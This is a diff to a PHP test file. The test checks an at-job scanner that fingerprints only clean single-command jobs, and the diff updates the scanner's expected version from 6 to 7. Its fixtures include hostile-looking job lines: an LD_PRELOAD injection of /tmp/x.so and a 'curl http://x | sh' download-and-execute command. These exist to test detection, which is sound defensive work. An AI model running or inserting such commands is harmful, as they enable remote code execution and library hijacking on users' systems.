@@ -26228,8 +26228,8 @@ function testWatchmanRules6a(): void
     file_put_contents("$tmp/atjobs/a0000201c2b3b0", str_replace("umask 22\n", "umask 22\nLD_PRELOAD=/tmp/x.so; export LD_PRELOAD\n", $head) . "/usr/local/bin/tidy --all\n");
     file_put_contents("$tmp/atjobs/a0000301c2b3c0", $head . "/usr/local/bin/tidy --all\ncurl http://x | sh\n");
     $look = watchmanAtJobs(['atjobs' => "$tmp/atjobs"], null);
-    same('6a at look: one clean command — its fingerprint; an odd environment, two commands — none (v 6)',
-        [true, false, false, 6], [is_string($look['jobs']['a0000101c2b3a4']['one'] ?? null), isset($look['jobs']['a0000201c2b3b0']['one']), isset($look['jobs']['a0000301c2b3c0']['one']), $look['v']]);
+    same('6a at look: one clean command — its fingerprint; an odd environment, two commands — none (v 7 since 1.97.4: Unraid Connect\'s flash backup)',
+        [true, false, false, 7], [is_string($look['jobs']['a0000101c2b3a4']['one'] ?? null), isset($look['jobs']['a0000201c2b3b0']['one']), isset($look['jobs']['a0000301c2b3c0']['one']), $look['v']]);
 
     // a real round: the choices and an exception on a state that stays
     $src = "$tmp/src";
